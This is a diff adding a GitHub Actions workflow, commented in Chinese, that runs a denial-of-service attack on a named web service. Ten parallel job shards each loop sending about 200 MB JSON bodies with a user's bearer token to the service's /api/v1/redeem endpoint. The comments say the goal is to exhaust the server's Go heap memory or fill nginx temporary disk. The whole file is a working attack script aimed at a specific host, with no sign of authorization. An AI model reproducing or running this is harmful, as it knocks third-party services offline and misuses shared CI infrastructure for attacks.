@@ -1,0 +1,56 @@
+name: oom
+
+# 面板接口 /api/v1/redeem 无路由级 body 上限（全局 256MB），ShouldBindJSON 整包读入并解码
+# 用普通用户 JWT 提交大 JSON 字段 -> Go 堆内存放大 -> OOM / nginx 临时文件写盘
+on:
+  workflow_dispatch:
+    inputs:
+      size_mb:
+        default: "200"
+      conc:
+        default: "2"
+      duration:
+        default: "540"
+      token:
+        default: ""
+
+jobs:
+  oom:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    strategy:
+      fail-fast: false
+      max-parallel: 10
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]
+    steps:
+      - name: big-body redeem
+        env:
+          SIZE: ${{ inputs.size_mb }}
+          CONC: ${{ inputs.conc }}
+          DUR: ${{ inputs.duration }}
+          TOKEN: ${{ inputs.token }}
+        run: |
+          python3 - <<'PY'
+          import os, ssl, http.client, time, threading
+          host="api.xjzznb.xyz"; size=int(os.environ["SIZE"]); conc=int(os.environ["CONC"]); dur=int(os.environ["DUR"]); tok=os.environ["TOKEN"]
+          body=b'{"code":"'+b"A"*(size*1024*1024)+b'"}'
+          print("body bytes", len(body), "conc", conc, flush=True)
+          stop=time.time()+dur; stats={}; lock=threading.Lock()
+          def bump(k):
+              with lock: stats[k]=stats.get(k,0)+1
+          def worker():
+              while time.time()<stop:
+                  try:
+                      c=http.client.HTTPSConnection(host,443,timeout=90,context=ssl.create_default_context())
+                      c.request("POST","/api/v1/redeem",body=body,headers={"Authorization":"Bearer "+tok,"Content-Type":"application/json"})
+                      r=c.getresponse(); r.read(); bump(r.status); c.close()
+                  except Exception as e:
+                      bump(type(e).__name__)
+          ts=[threading.Thread(target=worker,daemon=True) for _ in range(conc)]
+          [t.start() for t in ts]
+          while time.time()<stop:
+              time.sleep(10); print(time.strftime("%H:%M:%S"), "stats", dict(stats), flush=True)
+          [t.join(timeout=5) for t in ts]
+          print("final", dict(stats), flush=True)
+          PY
